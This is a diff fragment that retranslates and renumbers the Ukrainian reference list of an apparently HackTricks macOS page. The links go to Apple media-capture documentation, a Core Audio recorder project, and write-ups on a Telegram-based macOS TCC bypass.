-- [6] [Vicarius vsociety - CVE-2023-26818: Exploit обходу macOS TCC за допомогою Telegram (частина 1)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-exploit-macos-tcc-bypass-w-telegram-part-1-2)
-- [7] [Apple Developer - Захоплення системного аудіо за допомогою Core Audio taps](https://developer.apple.com/documentation/coreaudio/capturing-system-audio-with-core-audio-taps)
-- [8] [catap - Python bindings і recorder для Core Audio process taps](https://github.com/sbetko/catap)
+- [3] [Apple Developer — Запит авторизації на захоплення медіа в macOS](https://developer.apple.com/documentation/bundleresources/requesting-authorization-for-media-capture-on-macos?language=objc)
+- [4] [Apple Developer — Захоплення HDR-вмісту за допомогою ScreenCaptureKit (WWDC24)](https://developer.apple.com/videos/play/wwdc2024/10088/)
+- [5] [vsociety — CVE-2023-26818: обхід macOS TCC за допомогою Telegram через ін’єкцію DyLib, частина 1](https://vsociety.medium.com/cve-2023-26818-macos-tcc-bypass-with-telegram-using-dylib-injection-part1-768b34efd8c4)
+- [6] [Vicarius vsociety — CVE-2023-26818: експлуатація обходу macOS TCC за допомогою Telegram (частина 1)](https://www.vicarius.io/vsociety/posts/cve-2023-26818-exploit-macos-tcc-bypass-w-telegram-part-1-2)
+- [7] [Apple Developer — Захоплення системного аудіо за допомогою перехоплювачів Core Audio](https://developer.apple.com/documentation/coreaudio/capturing-system-audio-with-core-audio-taps)
+- [8] [catap — Прив’язки Python і засіб запису для перехоплювачів процесів Core Audio](https://github.com/sbetko/catap)
 
 {{#include ../../../../banners/hacktricks-training.md}}
